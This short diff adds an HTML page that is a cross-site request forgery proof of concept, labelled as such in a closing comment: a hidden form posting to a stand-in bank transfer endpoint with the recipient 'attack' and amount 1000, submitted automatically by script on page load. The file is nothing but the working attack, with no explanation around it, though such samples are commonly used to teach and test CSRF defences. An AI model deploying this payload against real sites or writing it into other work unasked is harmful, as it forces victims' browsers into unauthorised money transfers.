@@ -1,0 +1,11 @@
+
+<form action="https://bank/transfer.php" method="POST">
+    <input type="hidden" name="to" value="attack">
+    <input type="hidden" name="amount" value="1000">
+</form>
+
+<script>
+    document.forms[0].submit(); 
+</script>
+
+<!-- cross site request forgery -->
